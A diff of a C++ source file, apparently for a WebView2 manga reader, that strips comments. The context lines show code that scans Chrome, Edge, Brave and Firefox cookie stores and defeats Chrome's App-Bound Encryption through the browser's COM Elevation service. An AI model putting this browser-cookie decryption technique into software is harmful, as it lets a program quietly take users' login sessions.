@@ -24,8 +24,8 @@
 #include "abe_helper_bytes.h"
 #endif
 
-// BSTRها (SysAllocStringByteLen و…) در oleaut32 هستند — لینکرِ
-// MSVC خودش این را میگیرد؛ خطِ لینکِ CI هم صریح دارد.
+
+
 #if defined(_MSC_VER)
 #pragma comment(lib, "oleaut32.lib")
 #endif
@@ -925,8 +925,8 @@ static std::wstring MtSearchOrUrl(const std::wstring &s) {
            + MtWideFromAscii(MtUrlEncode(s));
 }
 
-// بیلی‌بیلی: با isCalled=true در URL، اسپاِ فصل ریدایرکتِ خودکارِ بازکردنِ اپ
-// (bilicomic://...) را انجام نمیدهد و خواندنِ وب ادامه مییابد
+
+
 static std::wstring MtFixSiteUrl(const std::wstring &u) {
     static const wchar_t *BILI_HTTPS = L"https://manga.bilibili.com/m/";
     static const wchar_t *BILI_HTTP = L"http://manga.bilibili.com/m/";
@@ -1696,7 +1696,6 @@ static void MtAisOpenLogin(void) {
     }
 }
 
-/* ---- system-browser cookie scan (Chrome/Edge/Brave/Chromium + Firefox) ---- */
 
 struct sqlite3;
 struct sqlite3_stmt;
@@ -2015,7 +2014,6 @@ static std::string MtJsonEsc(const std::string &s)
     return out;
 }
 
-/* Portable RFC 7748 X25519 (TweetNaCl field arithmetic) */
 typedef int64_t MtGf[16];
 static void MtGfCar(MtGf o)
 {
@@ -2226,9 +2224,9 @@ static BOOL MtCookieSafe(const std::string &s)
         && s.find('\'') == std::string::npos;
 }
 
-// v20/App-Bound (Chrome 127+) — COM به سرویسِ Elevation مرورگر
-// (روشِ xaitax). کروم/بریو: DecryptData در اسلاتِ ۵؛ اج: اسلاتِ ۸
-// (زنجیرهٔ IElevatorEdgeBase سه متدِ ناشناسِ بیشتر دارد).
+
+
+
 struct MtIElevatorChrome {
     virtual HRESULT STDMETHODCALLTYPE QueryInterface(
         const IID &, void **) = 0;
@@ -2676,7 +2674,7 @@ static BOOL MtWinHttpPost(const std::wstring &hdrs, std::string &respOut)
             HINET hReq = pReq(
                 hConn, L"POST",
                 L"/oauth/multilogin?source=ChromiumAccountReconcilorDice&reuseCookies=0",
-                NULL, NULL, NULL, 0x00800000 /* WINHTTP_FLAG_SECURE */);
+                NULL, NULL, NULL, 0x00800000 );
             if (hReq) {
                 char body[2] = " ";
                 if (pSend(hReq, hdrs.c_str(), (DWORD)hdrs.size(),
@@ -2994,7 +2992,7 @@ static void MtAisScanChromium(const char *label, const std::wstring &userData,
     std::string lsText = MtReadFileW(userData + L"\\Local State");
     if (lsText.empty())
         return;
-    // کلیدها: اول app-bound (v20 — کروم ۱۲۷+)، بعد DPAPI (قدیمی)
+    
     std::vector<std::vector<unsigned char>> keys;
     std::string abeKey = MtJsonStr(lsText, "app_bound_encrypted_key", 0);
     if (!abeKey.empty()) {
@@ -3477,8 +3475,8 @@ HRESULT MtAisCookieHandler::Impl(
 
 HRESULT MtNavStartHandler::NavStartImpl(
         ICoreWebView2 *sender, ICoreWebView2NavigationStartingEventArgs *args) {
-    // بلاکِ اسکیم‌های غیر-HTTP (مثل bilicomic:// بیلی‌بیلی) — وگرنه WebView2
-    // صفحهٔ خطا نشان میدهد و کاربر گیر میکند
+    
+    
     LPWSTR uri = NULL;
     if (SUCCEEDED(args->get_Uri(&uri)) && uri != NULL) {
         BOOL httpOk = _wcsnicmp(uri, L"http://", 7) == 0 ||
